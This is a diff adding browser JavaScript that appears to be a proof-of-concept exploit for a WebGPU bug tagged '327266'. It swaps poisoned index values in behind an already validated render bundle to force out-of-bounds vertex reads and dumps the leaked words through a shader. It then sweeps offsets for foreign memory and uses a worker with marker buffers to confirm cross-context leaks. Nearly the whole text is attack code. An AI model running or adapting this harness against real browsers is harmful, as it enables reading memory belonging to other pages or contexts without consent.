+    "@fragment fn fs(in: VSOut) -> @location(0) vec4f { outb[0] = in.raw.x; outb[1] = in.raw.y; outb[2] = in.raw.z; outb[3] = in.raw.w; return vec4f(0, 0, 0, 1); }"
+  ].join("\n") });
+  var pipeline = device.createRenderPipeline({
+    layout: "auto",
+    vertex: { module: module, entryPoint: "vs", buffers: [{ arrayStride: VERTEX_STRIDE, stepMode: "vertex", attributes: [{ shaderLocation: 0, offset: 0, format: "float32x4" }] }] },
+    fragment: { module: module, entryPoint: "fs", targets: [{ format: format }] },
+    primitive: { topology: "point-list" }
+  });
+  var outBuffer = device.createBuffer({ size: 16, usage: GPUBufferUsage.STORAGE | GPUBufferUsage.COPY_SRC | GPUBufferUsage.COPY_DST });
+  queue.writeBuffer(outBuffer, 0, new Uint32Array(SENTINEL));
+  var bindGroup = device.createBindGroup({ layout: pipeline.getBindGroupLayout(0), entries: [{ binding: 0, resource: { buffer: outBuffer } }] });
+  var vertexData = new Float32Array(VERTEX_COUNT * VERTEX_STRIDE / 4);
+  for (var vi = 0; vi < VERTEX_COUNT; ++vi) vertexData.set([0, 1, 0, 1], vi * VERTEX_STRIDE / 4);
+  var vertexBuffer = device.createBuffer({ size: vertexData.byteLength, usage: GPUBufferUsage.VERTEX | GPUBufferUsage.COPY_DST });
+  queue.writeBuffer(vertexBuffer, 0, vertexData);
+  var indexBuffer = device.createBuffer({ size: INDEX_COUNT * 4, usage: GPUBufferUsage.INDEX | GPUBufferUsage.COPY_DST });
+  var poisonBuffer = device.createBuffer({ size: INDEX_COUNT * 4, usage: GPUBufferUsage.COPY_SRC, mappedAtCreation: true });
+  new Uint32Array(poisonBuffer.getMappedRange()).fill(POISON);
+  poisonBuffer.unmap();
+  var inBoundsIndices = new Uint32Array(INDEX_COUNT);
+  for (var ii = 0; ii < INDEX_COUNT; ++ii) inBoundsIndices[ii] = ii % VERTEX_COUNT;
+  queue.writeBuffer(indexBuffer, 0, inBoundsIndices);
+  var indirectBuffer = device.createBuffer({ size: 20, usage: GPUBufferUsage.INDIRECT | GPUBufferUsage.COPY_DST });
+  queue.writeBuffer(indirectBuffer, 0, new Uint32Array([INDEX_COUNT, 1, 0, 0, 0]));
+  var bundleEncoder = device.createRenderBundleEncoder({ colorFormats: [format] });
+  bundleEncoder.setPipeline(pipeline);
+  bundleEncoder.setBindGroup(0, bindGroup);
+  bundleEncoder.setVertexBuffer(0, vertexBuffer);
+  bundleEncoder.setIndexBuffer(indexBuffer, "uint32");
+  bundleEncoder.drawIndexedIndirect(indirectBuffer, 0);
+  var bundle = bundleEncoder.finish();
+  var victimTexture = device.createTexture({ size: [1, 1], format: format, usage: GPUTextureUsage.RENDER_ATTACHMENT | GPUTextureUsage.COPY_SRC });
+  var scratchTexture = device.createTexture({ size: [1, 1], format: format, usage: GPUTextureUsage.RENDER_ATTACHMENT });
+  var warmReadback = device.createBuffer({ size: 256, usage: GPUBufferUsage.COPY_DST | GPUBufferUsage.MAP_READ });
+  var poisonReadback = device.createBuffer({ size: 256, usage: GPUBufferUsage.COPY_DST | GPUBufferUsage.MAP_READ });
+  var rawReadback = device.createBuffer({ size: 16, usage: GPUBufferUsage.COPY_DST | GPUBufferUsage.MAP_READ });
+  function recordExecuteBundles(enc, tex) {
+    var pass = enc.beginRenderPass({ colorAttachments: [{ view: tex.createView(), loadOp: "clear", storeOp: "store", clearValue: CLEAR_VALUE }] });
+    pass.executeBundles([bundle]);
+    pass.end();
+  }
+  async function settleSlotStamp() {
+    await queue.onSubmittedWorkDone();
+    queue.submit([device.createCommandEncoder().finish()]);
+    await queue.onSubmittedWorkDone();
+    await new Promise(function (r) { setTimeout(r, 700); });
+  }
+  async function readPixel(buffer) {
+    await buffer.mapAsync(GPUMapMode.READ);
+    var pixel = Array.from(new Uint8Array(buffer.getMappedRange(0, 4)));
+    buffer.unmap();
+    return pixel.join();
+  }
+  var e1 = device.createCommandEncoder(); recordExecuteBundles(e1, scratchTexture); queue.submit([e1.finish()]); await settleSlotStamp();
+  var e2 = device.createCommandEncoder(); recordExecuteBundles(e2, victimTexture); e2.copyTextureToBuffer({ texture: victimTexture }, { buffer: warmReadback, bytesPerRow: 256 }, [1, 1]); queue.submit([e2.finish()]); await queue.onSubmittedWorkDone();
+  var warmPixel = await readPixel(warmReadback);
+  if (warmPixel !== WARM_EXPECTED) throw new Error("warmPixel unexpected: " + warmPixel);
+  var pendingEncoder = device.createCommandEncoder();
+  pendingEncoder.copyBufferToBuffer(poisonBuffer, 0, indexBuffer, 0, INDEX_COUNT * 4);
+  var e3 = device.createCommandEncoder(); recordExecuteBundles(e3, scratchTexture); queue.submit([e3.finish()]); await settleSlotStamp();
+  recordExecuteBundles(pendingEncoder, victimTexture);
+  pendingEncoder.copyTextureToBuffer({ texture: victimTexture }, { buffer: poisonReadback, bytesPerRow: 256 }, [1, 1]);
+  pendingEncoder.copyBufferToBuffer(outBuffer, 0, rawReadback, 0, 16);
+  queue.submit([pendingEncoder.finish()]);
+  await queue.onSubmittedWorkDone();
+  var poisonPixel = await readPixel(poisonReadback);
+  await rawReadback.mapAsync(GPUMapMode.READ);
+  var rawBytes = new Uint8Array(rawReadback.getMappedRange().slice(0));
+  rawReadback.unmap();
+  var rawWords = new Uint32Array(rawBytes.buffer, rawBytes.byteOffset, 4);
+  var rawWordsHex = Array.from(rawWords).map(hex32);
+  var out = {
+    warmPixel: warmPixel,
+    poisonPixel: poisonPixel,
+    rawWords: rawWordsHex,
+    rawHex: Array.from(rawBytes).map(function (x) { return x.toString(16).padStart(2, "0"); }).join(""),
+    outBufferStillSentinel: Array.from(rawWords).every(function (w, i) { return (w >>> 0) === (SENTINEL[i] >>> 0); }),
+    poisonPixelIsCleared: poisonPixel === CLEARED,
+    poisonPixelIsBlack: poisonPixel === DREW_BLACK
+  };
+  out.drawRan = !out.outBufferStillSentinel;
+  var err = null;
+  try { var pe = await device.popErrorScope(); if (pe) err = ((pe.constructor && pe.constructor.name) || "GPUValidationError") + ": " + pe.message; } catch (e) { err = "popErrorScope threw: " + String(e); }
+  out.validationError = err;
+  return out;
+}
+function gpu327266Classify(rawWords, poison) {
+  var wv = (rawWords || []).map(function (w) { return parseInt(w, 16) >>> 0; });
+  var prov = wv.map(function (w) {
+    if (w === 0) return "zero";
+    if (w === (poison >>> 0)) return "poison";
+    if (w >= 0x50ada000 && w < 0x50ae0000) return "worker_donor";
+    if (w === 0xdeadbeef || w === 0xcafebabe || w === 0x41414141 || w === 0x42424242) return "sentinel";
+    return "UNEXPECTED";
+  });
+  var kinds = prov.join(",");
+  var verdict = "KNOWN_ONLY";
+  if (prov.indexOf("worker_donor") >= 0) verdict = "CROSS_CONTEXT_LEAK_CONFIRMED";
+  else if (prov.indexOf("UNEXPECTED") >= 0) verdict = "FOREIGN_UNEXPECTED_DATA";
+  else if (prov.every(function (k) { return k === "zero"; })) verdict = "NO_LEAK_ZERO";
+  else if (prov.every(function (k) { return k === "poison"; })) verdict = "OOB_POISON_ONLY";
+  return { verdict: verdict, provenance: prov, kinds: kinds };
+}
+async function gpu327266SweepCore(device, indexBase, indexCount, L) {
+  var queue = device.queue;
+  var VERTEX_COUNT = 4, VERTEX_STRIDE = 16;
+  var CLEAR_VALUE = { r: 1, g: 0, b: 0, a: 1 };
+  var CLEARED = "255,0,0,255", DREW_BLACK = "0,0,0,255", WARM_EXPECTED = "0,0,0,255";
+  var SENTINEL = [0xdeadbeef, 0xcafebabe, 0x41414141, 0x42424242];
+  var hex32 = function (w) { return "0x" + (w >>> 0).toString(16).padStart(8, "0"); };
+  var format = "rgba8unorm";
+  var maxIdx = indexBase + indexCount - 1;
+  var outBytes = (maxIdx + 1) * 16;
+  if (outBytes > 16 * 1024 * 1024) throw new Error("outBuffer too large: " + outBytes);
+  device.pushErrorScope("validation");
+  var module = device.createShaderModule({ label: "327266-sweep", code: [
+    "struct VSOut { @builtin(position) pos: vec4f, @location(0) @interpolate(flat) raw: vec4<u32>, @location(1) @interpolate(flat) idx: u32, }",
+    "@group(0) @binding(0) var<storage, read_write> outb : array<u32>;",
+    "@vertex fn vs(@builtin(vertex_index) vidx: u32, @location(0) v: vec4f) -> VSOut { var o: VSOut; o.pos = vec4f(0, 0, 0, 1); o.raw = bitcast<vec4<u32>>(v); o.idx = vidx; return o; }",
+    "@fragment fn fs(in: VSOut) -> @location(0) vec4f { outb[in.idx * 4u + 0u] = in.raw.x; outb[in.idx * 4u + 1u] = in.raw.y; outb[in.idx * 4u + 2u] = in.raw.z; outb[in.idx * 4u + 3u] = in.raw.w; return vec4f(0, 0, 0, 1); }"
+  ].join("\n") });
+  var pipeline = device.createRenderPipeline({
+    layout: "auto",
+    vertex: { module: module, entryPoint: "vs", buffers: [{ arrayStride: VERTEX_STRIDE, stepMode: "vertex", attributes: [{ shaderLocation: 0, offset: 0, format: "float32x4" }] }] },
+    fragment: { module: module, entryPoint: "fs", targets: [{ format: format }] },
+    primitive: { topology: "point-list" }
+  });
+  var outBuffer = device.createBuffer({ size: outBytes, usage: GPUBufferUsage.STORAGE | GPUBufferUsage.COPY_SRC | GPUBufferUsage.COPY_DST });
+  var initWords = new Uint32Array(Math.min(outBytes / 4, 4096));
+  for (var si = 0; si < initWords.length; si++) initWords[si] = 0xdeadbeef;
+  queue.writeBuffer(outBuffer, 0, initWords);
+  var bindGroup = device.createBindGroup({ layout: pipeline.getBindGroupLayout(0), entries: [{ binding: 0, resource: { buffer: outBuffer } }] });
+  var vertexData = new Float32Array(VERTEX_COUNT * VERTEX_STRIDE / 4);
+  for (var vi = 0; vi < VERTEX_COUNT; ++vi) vertexData.set([0, 1, 0, 1], vi * VERTEX_STRIDE / 4);
+  var vertexBuffer = device.createBuffer({ size: vertexData.byteLength, usage: GPUBufferUsage.VERTEX | GPUBufferUsage.COPY_DST });
+  queue.writeBuffer(vertexBuffer, 0, vertexData);
+  var indexBuffer = device.createBuffer({ size: indexCount * 4, usage: GPUBufferUsage.INDEX | GPUBufferUsage.COPY_DST });
+  var poisonBuffer = device.createBuffer({ size: indexCount * 4, usage: GPUBufferUsage.COPY_SRC, mappedAtCreation: true });
+  var poisonWords = new Uint32Array(poisonBuffer.getMappedRange());
+  for (var pi = 0; pi < indexCount; ++pi) poisonWords[pi] = indexBase + pi;
+  poisonBuffer.unmap();
+  var inBoundsIndices = new Uint32Array(indexCount);
+  for (var ii = 0; ii < indexCount; ++ii) inBoundsIndices[ii] = ii % VERTEX_COUNT;
+  queue.writeBuffer(indexBuffer, 0, inBoundsIndices);
+  var indirectBuffer = device.createBuffer({ size: 20, usage: GPUBufferUsage.INDIRECT | GPUBufferUsage.COPY_DST });
+  queue.writeBuffer(indirectBuffer, 0, new Uint32Array([indexCount, 1, 0, 0, 0]));
+  var bundleEncoder = device.createRenderBundleEncoder({ colorFormats: [format] });
+  bundleEncoder.setPipeline(pipeline);
+  bundleEncoder.setBindGroup(0, bindGroup);
+  bundleEncoder.setVertexBuffer(0, vertexBuffer);
+  bundleEncoder.setIndexBuffer(indexBuffer, "uint32");
+  bundleEncoder.drawIndexedIndirect(indirectBuffer, 0);
+  var bundle = bundleEncoder.finish();
+  var victimTexture = device.createTexture({ size: [1, 1], format: format, usage: GPUTextureUsage.RENDER_ATTACHMENT | GPUTextureUsage.COPY_SRC });
+  var scratchTexture = device.createTexture({ size: [1, 1], format: format, usage: GPUTextureUsage.RENDER_ATTACHMENT });
+  var warmReadback = device.createBuffer({ size: 256, usage: GPUBufferUsage.COPY_DST | GPUBufferUsage.MAP_READ });
+  var poisonReadback = device.createBuffer({ size: 256, usage: GPUBufferUsage.COPY_DST | GPUBufferUsage.MAP_READ });
+  var rawReadback = device.createBuffer({ size: outBytes, usage: GPUBufferUsage.COPY_DST | GPUBufferUsage.MAP_READ });
+  function recordExecuteBundles(enc, tex) {
+    var pass = enc.beginRenderPass({ colorAttachments: [{ view: tex.createView(), loadOp: "clear", storeOp: "store", clearValue: CLEAR_VALUE }] });
+    pass.executeBundles([bundle]);
+    pass.end();
+  }
+  async function settleSlotStamp() {
+    await queue.onSubmittedWorkDone();
+    queue.submit([device.createCommandEncoder().finish()]);
+    await queue.onSubmittedWorkDone();
+    await new Promise(function (r) { setTimeout(r, 700); });
+  }
+  async function readPixel(buffer) {
+    await buffer.mapAsync(GPUMapMode.READ);
+    var pixel = Array.from(new Uint8Array(buffer.getMappedRange(0, 4)));
+    buffer.unmap();
+    return pixel.join();
+  }
+  var e1 = device.createCommandEncoder(); recordExecuteBundles(e1, scratchTexture); queue.submit([e1.finish()]); await settleSlotStamp();
+  var e2 = device.createCommandEncoder(); recordExecuteBundles(e2, victimTexture); e2.copyTextureToBuffer({ texture: victimTexture }, { buffer: warmReadback, bytesPerRow: 256 }, [1, 1]); queue.submit([e2.finish()]); await queue.onSubmittedWorkDone();
+  var warmPixel = await readPixel(warmReadback);
+  if (warmPixel !== WARM_EXPECTED) throw new Error("warmPixel unexpected: " + warmPixel);
+  var pendingEncoder = device.createCommandEncoder();
+  pendingEncoder.copyBufferToBuffer(poisonBuffer, 0, indexBuffer, 0, indexCount * 4);
+  var e3 = device.createCommandEncoder(); recordExecuteBundles(e3, scratchTexture); queue.submit([e3.finish()]); await settleSlotStamp();
+  recordExecuteBundles(pendingEncoder, victimTexture);
+  pendingEncoder.copyTextureToBuffer({ texture: victimTexture }, { buffer: poisonReadback, bytesPerRow: 256 }, [1, 1]);
+  pendingEncoder.copyBufferToBuffer(outBuffer, 0, rawReadback, 0, outBytes);
+  queue.submit([pendingEncoder.finish()]);
+  await queue.onSubmittedWorkDone();
+  var poisonPixel = await readPixel(poisonReadback);
+  await rawReadback.mapAsync(GPUMapMode.READ);
+  var rawAll = new Uint8Array(rawReadback.getMappedRange().slice(0));
+  rawReadback.unmap();
+  var allWords = new Uint32Array(rawAll.buffer, rawAll.byteOffset, Math.floor(rawAll.byteLength / 4));
+  var startWord = indexBase * 4;
+  var take = indexCount * 4;
+  var rawU32 = Array.prototype.slice.call(allWords.subarray(startWord, startWord + take));
+  var rawWordsHex = rawU32.map(hex32);
+  var out = {
+    warmPixel: warmPixel,
+    poisonPixel: poisonPixel,
+    rawWords: rawWordsHex,
+    rawU32: rawU32,
+    poisonPixelIsCleared: poisonPixel === CLEARED,
+    poisonPixelIsBlack: poisonPixel === DREW_BLACK,
+    indexBase: indexBase,
+    indexCount: indexCount,
+    readBytes: indexCount * 16
+  };
+  var err = null;
+  try { var pe = await device.popErrorScope(); if (pe) err = ((pe.constructor && pe.constructor.name) || "GPUValidationError") + ": " + pe.message; } catch (e) { err = "popErrorScope threw: " + String(e); }
+  out.validationError = err;
+  return out;
+}
+async function gpuRun327266Foreign() {
+  if (gpuState.running) return;
+  var offEl = $("gpu266fOffset"), readEl = $("gpu266fRead");
+  var offSel = offEl ? String(offEl.value || "auto").trim() : "auto";
+  var readBytes = readEl ? parseInt(readEl.value, 10) : 1024;
+  if (!isFinite(readBytes) || [512, 1024, 2048, 4096].indexOf(readBytes) < 0) readBytes = 1024;
+  var indexCount = readBytes / 16;
+  var autoOffsets = [1280, 1536, 4352];
+  var offsets = [];
+  if (offSel.toLowerCase() === "auto") offsets = autoOffsets;
+  else {
+    var ov = gpuParseU32(offSel, 1280);
+    if (ov >= 16 && (ov % 16) === 0 && ov <= 65536) offsets = [ov];
+    else offsets = [1280];
+  }
+  gpuState.running = true;
+  gpuState.cancel = false;
+  var seq = ++gpuState.seq;
+  gpuState.device = null;
+  var runBtn = $("gpu266fRun"), stopBtn = $("gpu266fStop");
+  if (runBtn) runBtn.disabled = true;
+  if (stopBtn) stopBtn.disabled = false;
+  var logEl = $("gpu266fLog"), logs = [];
+  function L(s) { logs.push("[" + nowStr() + "] " + s); if (logs.length > 120) logs.shift(); if (logEl) { logEl.textContent = logs.join("\n"); try { logEl.scrollTop = logEl.scrollHeight; } catch (e) {} } }
+  function S(id, v) { var e = $(id); if (e) e.textContent = String(v == null ? "—" : v); }
+  S("gpu266fVerdict", "running…"); S("gpu266fOffset", "—"); S("gpu266fRead", "—"); S("gpu266fCount", "—"); S("gpu266fVal", "—");
+  S("gpu266fWords", "—"); S("gpu266fAll", "—");
+  L("foreign word sweep: offsets=" + offsets.join(",") + " read=" + readBytes + "B (" + indexCount + " windows), no canary");
+  var found = null, last = null;
+  try {
+    var nav = gpuNavigatorInfo();
+    if (!nav) throw new Error("navigator.gpu unavailable");
+    for (var oi = 0; oi < offsets.length; oi++) {
+      if (gpuState.cancel || gpuState.seq !== seq) break;
+      var offset = offsets[oi], indexBase = offset / 16;
+      S("gpu266fOffset", offset + " B"); S("gpu266fRead", readBytes + " B");
+      L("offset " + offset + " B (indexBase=" + indexBase + ")");
+      var device = null;
+      try {
+        var adapter = await nav.gpu.requestAdapter({});
+        if (!adapter) throw new Error("requestAdapter returned null");
+        device = await adapter.requestDevice({});
+        gpuState.device = device;
+        var lost = false, lostState = null;
+        device.addEventListener("uncapturederror", function () {});
+        device.lost.then(function (i) { lost = true; lostState = { reason: i.reason, message: i.message }; });
+        var r = await gpu327266SweepCore(device, indexBase, indexCount, L);
+        var wv = r.rawU32;
+        var unknownList = [], unknownCount = 0, zeroCount = 0, otherKnown = 0;
+        for (var wi = 0; wi < wv.length; wi++) {
+          var w = wv[wi] >>> 0;
+          var offB = offset + wi * 4;
+          var isUnknown = true;
+          if (w === 0) { zeroCount++; isUnknown = false; }
+          else if (w === 0xff000000 || w === 0xdeadbeef || w === 0xcafebabe || w === 0x41414141 || w === 0x42424242) { otherKnown++; isUnknown = false; }
+          else if (w >= 0x50ada000 && w < 0x50ae0000) { otherKnown++; isUnknown = false; }
+          if (isUnknown) {
+            unknownCount++;
+            if (unknownList.length < 128) unknownList.push("+0x" + offB.toString(16) + ": " + r.rawWords[wi]);
+          }
+        }
+        var verdict = unknownCount > 0 ? "UNKNOWN_FOREIGN_FOUND" : (zeroCount === wv.length ? "ALL_ZERO" : "KNOWN_ONLY");
+        var rec = { offset: offset, indexBase: indexBase, indexCount: indexCount, readBytes: readBytes, verdict: verdict, unknownCount: unknownCount, unknownWords: unknownList, rawWords: r.rawWords, validationError: r.validationError };
+        last = rec;
+        try { window.__gpu266fLast = rec; } catch (eLast) {}
+        L("  read=" + r.readBytes + "B unknown=" + unknownCount + " zero=" + zeroCount + " otherKnown=" + otherKnown + " verdict=" + verdict + " valErr=" + (r.validationError || "null"));
+        if (unknownList.length) L("  unknown words: " + unknownList.slice(0, 8).join(" | "));
+        S("gpu266fVerdict", verdict);
+        S("gpu266fCount", unknownCount + " / " + wv.length);
+        S("gpu266fVal", r.validationError || "null");
+        S("gpu266fWords", unknownList.length ? unknownList.join("\n") : "—");
+        S("gpu266fAll", r.rawWords.join("\n"));
+        if (unknownCount > 0) { found = rec; L("  *** " + verdict + " at offset " + offset + " B ***"); break; }
+        if (lost) { L("  device lost: " + JSON.stringify(lostState)); break; }
+      } catch (eO) {
+        L("  offset " + offset + " error: " + ((eO && eO.message) || eO));
+      } finally {
+        if (device) { try { await device.queue.onSubmittedWorkDone(); } catch (eDone) {} }
+        if (gpuState.device === device) gpuState.device = null;
+        try { if (device) device.destroy(); } catch (eDD) {}
+      }
+      if (gpuState.cancel || gpuState.seq !== seq) break;
+    }
+    if (!found && last) { L("done: no unknown words found; last verdict=" + last.verdict); S("gpu266fVerdict", last.verdict); }
+  } catch (e) {
+    L("fatal: " + ((e && e.stack) || e));
+    S("gpu266fVerdict", "ERROR");
+  } finally {
+    if (gpuState.seq === seq || gpuState.cancel) {
+      gpuState.running = false;
+      gpuState.cancel = false;
+      if (runBtn) runBtn.disabled = false;
+      if (stopBtn) stopBtn.disabled = true;
+      L("ready for another explicit run");
+    }
+  }
+}
+async function gpuRun327266Cross() {
+  if (gpuState.running) return;
+  var offEl = $("gpu266xOffset"), readEl = $("gpu266xRead");
+  var offSel = offEl ? String(offEl.value || "auto").trim() : "auto";
+  var readBytes = readEl ? parseInt(readEl.value, 10) : 4096;
+  if (!isFinite(readBytes) || [512, 1024, 2048, 4096].indexOf(readBytes) < 0) readBytes = 4096;
+  var indexCount = readBytes / 16;
+  var attempts = 4;
+  var autoOffsets = [4096, 8192];
+  var fixedOffset = null;
+  if (offSel.toLowerCase() !== "auto") {
+    var ov = gpuParseU32(offSel, 4096);
+    if (ov >= 16 && (ov % 16) === 0 && ov <= 65536) fixedOffset = ov;
+    else fixedOffset = 4096;
+  }
+  gpuState.running = true;
+  gpuState.cancel = false;
+  var seq = ++gpuState.seq;
+  gpuState.device = null;
+  var runBtn = $("gpu266xRun"), stopBtn = $("gpu266xStop");
+  if (runBtn) runBtn.disabled = true;
+  if (stopBtn) stopBtn.disabled = false;
+  var logEl = $("gpu266xLog"), logs = [];
+  function L(s) { logs.push("[" + nowStr() + "] " + s); if (logs.length > 120) logs.shift(); if (logEl) { logEl.textContent = logs.join("\n"); try { logEl.scrollTop = logEl.scrollHeight; } catch (e) {} } }
+  function S(id, v) { var e = $(id); if (e) e.textContent = String(v == null ? "—" : v); }
+  S("gpu266xVerdict", "running…"); S("gpu266xWords", "—"); S("gpu266xDonorWords", "—"); S("gpu266xOffset", "—"); S("gpu266xRead", "—"); S("gpu266xDonor", "—"); S("gpu266xVal", "—");
+  L("cross-context sweep: attempts=" + attempts + " offset=" + (fixedOffset != null ? fixedOffset : "auto(4096/8192)") + " read=" + readBytes + "B (" + indexCount + " windows)");
+  var found = null, last = null, attemptsDone = 0;
+  var workerCode = [
+    "let dev = null; const bufs = [];",
+    "onmessage = async (e) => {",
+    "  if (e.data !== 'go') return;",
+    "  try {",
+    "    const ad = await navigator.gpu.requestAdapter({});",
+    "    dev = await ad.requestDevice({});",
+    "    for (let i = 0; i < 4; ++i) {",
+    "      const b = dev.createBuffer({ size: 4096, usage: GPUBufferUsage.COPY_DST });",
+    "      const tmp = new Uint32Array(1024);",
+    "      for (let j = 0; j < tmp.length; ++j) tmp[j] = (0x50ada000 | ((i + 1) << 8) | (j & 0xff)) >>> 0;",
+    "      dev.queue.writeBuffer(b, 0, tmp); bufs.push(b);",
+    "    }",
+    "    await dev.queue.onSubmittedWorkDone();",
+    "    postMessage('ready');",
+    "  } catch (err) { postMessage('err:' + err); }",
+    "};"
+  ].join("\n").replace("0x50ada000", "0x50ada000");
+  try {
+    var nav = gpuNavigatorInfo();
+    if (!nav) throw new Error("navigator.gpu unavailable");
+    for (var att = 1; att <= attempts; att++) {
+      if (gpuState.cancel || gpuState.seq !== seq) break;
+      attemptsDone = att;
+      var offset = fixedOffset != null ? fixedOffset : autoOffsets[(att - 1) % autoOffsets.length];
+      var indexBase = offset / 16;
+      S("gpu266xOffset", offset + " B");
+      S("gpu266xRead", readBytes + " B");
+      L("attempt " + att + "/" + attempts + ": worker donors, offset=" + offset + " B indexBase=" + indexBase + " read=" + readBytes + "B");
+      var worker = null, device = null;
+      try {
+        worker = new Worker(URL.createObjectURL(new Blob([workerCode], { type: "text/javascript" })));
+        var ready = await new Promise(function (res) {
+          worker.onmessage = function (e) { res(e.data); };
+          worker.postMessage("go");
+          setTimeout(function () { res("timeout"); }, 8000);
+        });
+        L("  worker donor: " + ready);
+        try { worker.terminate(); } catch (eWT) {}
+        worker = null;
+        await new Promise(function (r) { setTimeout(r, 200); });
+        var adapter = await nav.gpu.requestAdapter({});
+        if (!adapter) throw new Error("requestAdapter returned null");
+        device = await adapter.requestDevice({});
+        gpuState.device = device;
+        var lost = false, lostState = null, uncaptured = [];
+        device.addEventListener("uncapturederror", function (ev) { try { uncaptured.push(String((ev.error && ev.error.message) || ev.error)); } catch (e) {} });
+        device.lost.then(function (i) { lost = true; lostState = { reason: i.reason, message: i.message }; });
+        var r = await gpu327266SweepCore(device, indexBase, indexCount, L);
+        var wv = r.rawU32;
+        var donorCount = 0, unexpectedCount = 0, zeroCount = 0, poisonCount = 0;
+        var donorList = [], unexpectedList = [];
+        for (var wi = 0; wi < wv.length; wi++) {
+          var w = wv[wi] >>> 0;
+          var offB = offset + wi * 4;
+          if (w === 0) zeroCount++;
+          else if (w >= 0x50ada000 && w < 0x50ae0000) { donorCount++; if (donorList.length < 64) donorList.push("+0x" + offB.toString(16) + ": " + r.rawWords[wi]); }
+          else if (w === 0xdeadbeef || w === 0xcafebabe || w === 0x41414141 || w === 0x42424242) {}
+          else { unexpectedCount++; if (unexpectedList.length < 32) unexpectedList.push("+0x" + offB.toString(16) + ": " + r.rawWords[wi]); }
+        }
+        var donorText = donorList.length ? donorList.join("\n") : "—";
+        if (unexpectedList.length) donorText += (donorList.length ? "\n" : "") + "OTHER (non-canary):\n" + unexpectedList.join("\n");
+        try { window.__gpu266xLast = rec; } catch (eLast) {}
+        var verdict = "KNOWN_ONLY";
+        if (donorCount > 0) verdict = "CROSS_CONTEXT_LEAK_CONFIRMED";
+        else if (unexpectedCount > 0) verdict = "FOREIGN_UNEXPECTED_DATA";
+        else if (zeroCount === wv.length) verdict = "NO_LEAK_ZERO";
+        var rec = { attempt: att, offset: offset, indexBase: indexBase, indexCount: indexCount, readBytes: readBytes,
+          rawWords: r.rawWords, poisonPixel: r.poisonPixel || r.poisonPixel, validationError: r.validationError,
+          verdict: verdict, donorWords: donorCount, unexpectedWords: unexpectedCount, zeroWords: zeroCount };
+        last = rec;
+        L("  read=" + r.readBytes + "B words=" + wv.length + " donorWords=" + donorCount + " unexpected=" + unexpectedCount + " zero=" + zeroCount + " verdict=" + verdict + " valErr=" + (r.validationError || "null"));
+        if (donorCount > 0) {
+          L("  donor words: " + r.rawWords.slice(0, 16).join(" ") + (r.rawWords.length > 16 ? " …" : ""));
+        }
+        S("gpu266xVerdict", verdict);
+        S("gpu266xDonor", donorCount + " / " + wv.length);
+        S("gpu266xDonorWords", donorText);
+        S("gpu266xVal", r.validationError || "null");
+        S("gpu266xWords", r.rawWords.join("\n"));
+        if (verdict === "CROSS_CONTEXT_LEAK_CONFIRMED" || verdict === "FOREIGN_UNEXPECTED_DATA") {
+          found = rec;
+          L("  *** " + verdict + " offset=" + offset + "B donorWords=" + donorCount + "/" + wv.length + " ***");
+          break;
+        }
+        if (lost) { L("  device lost: " + JSON.stringify(lostState)); break; }
+      } catch (eAtt) {
+        L("  attempt " + att + " error: " + ((eAtt && eAtt.message) || eAtt));
+      } finally {
+        if (worker) { try { worker.terminate(); } catch (eWT2) {} }
+        if (device) { try { await device.queue.onSubmittedWorkDone(); } catch (eDone) {} }
+        if (gpuState.device === device) gpuState.device = null;
+        try { if (device) device.destroy(); } catch (eDD) {}
+      }
+      if (gpuState.cancel || gpuState.seq !== seq) break;
+    }
+    if (!found && last) {
+      L("done: no cross-context donor found in " + attemptsDone + " attempt(s); last verdict=" + last.verdict);
+      S("gpu266xVerdict", last.verdict);
+    } else if (!found) {
+      L("done: no result");
+    }
+  } catch (e) {
+    L("fatal: " + ((e && e.stack) || e));
+    S("gpu266xVerdict", "ERROR");
+  } finally {
+    if (gpuState.seq === seq || gpuState.cancel) {
+      gpuState.running = false;
+      gpuState.cancel = false;
+      if (runBtn) runBtn.disabled = false;
+      if (stopBtn) stopBtn.disabled = true;
+      L("ready for another explicit run");
+    }
+  }
+}
+async function gpuRun327266() {
+  if (gpuState.running) return;
+  var poisonEl = $("gpu266Poison");
+  var poison = gpuParseU32(poisonEl && poisonEl.value, 16);
+  if (poison === 0 || poison > 1024) poison = 16;
+  var POISON = poison;
+  var INDEX_COUNT = 32, VERTEX_COUNT = 4, VERTEX_STRIDE = 16;
+  var CLEAR_VALUE = { r: 1, g: 0, b: 0, a: 1 };
+  var CLEARED = "255,0,0,255", DREW_BLACK = "0,0,0,255", WARM_EXPECTED = "0,0,0,255";
+  var SENTINEL = [0xdeadbeef, 0xcafebabe, 0x41414141, 0x42424242];
+  var hex32 = function (w) { return "0x" + (w >>> 0).toString(16).padStart(8, "0"); };
+  var hexBytes = function (u8) { return Array.from(u8).map(function (x) { return x.toString(16).padStart(2, "0"); }).join(""); };
+
+  gpuState.running = true;
+  gpuState.cancel = false;
+  var seq = ++gpuState.seq;
+  gpuState.device = null;
+  var runBtn = $("gpu266Run"), stopBtn = $("gpu266Stop");
+  if (runBtn) runBtn.disabled = true;
+  if (stopBtn) stopBtn.disabled = false;
+  var logEl = $("gpu266Log");
+  var logs = [];
+  function L(s) {
+    logs.push("[" + nowStr() + "] " + s);
+    if (logs.length > 80) logs.shift();
+    if (logEl) { logEl.textContent = logs.join("\n"); try { logEl.scrollTop = logEl.scrollHeight; } catch (e) {} }
+  }
+  function S(id, v) { var e = $(id); if (e) e.textContent = String(v == null ? "—" : v); }
+  S("gpu266Verdict", "running…"); S("gpu266Pixel", "—"); S("gpu266Words", "—");
+  S("gpu266Hex", "—"); S("gpu266Val", "—"); S("gpu266Device", "starting");
+  L("run 327266 OOB read: poison=0x" + POISON.toString(16) + " (" + POISON + ") offset=" + (POISON * 16) + " B");
+  var uncaptured = [], device = null, lost = false, lostState = null;
+  var out = { verdict: null };
+  try {
+    var nav = gpuNavigatorInfo();
+    if (!nav) throw new Error("navigator.gpu unavailable");
+    var adapter = await nav.gpu.requestAdapter({});
+    if (!adapter) throw new Error("requestAdapter returned null");
+    device = await adapter.requestDevice({});
+    gpuState.device = device;
+    device.addEventListener("uncapturederror", function (ev) {
+      try { var m = String((ev.error && ev.error.message) || ev.error); uncaptured.push(m); L("uncaptured: " + m); } catch (e) {}
+    });
+    device.lost.then(function (i) { lost = true; lostState = { reason: i.reason, message: i.message }; L("device.lost: " + i.reason + " " + (i.message || "")); });
+    var queue = device.queue;
+    device.pushErrorScope("validation");
+    var format = "rgba8unorm";
+    var module = device.createShaderModule({ label: "327266", code: [
+      "struct VSOut { @builtin(position) pos: vec4f, @location(0) @interpolate(flat) raw: vec4<u32>, }",
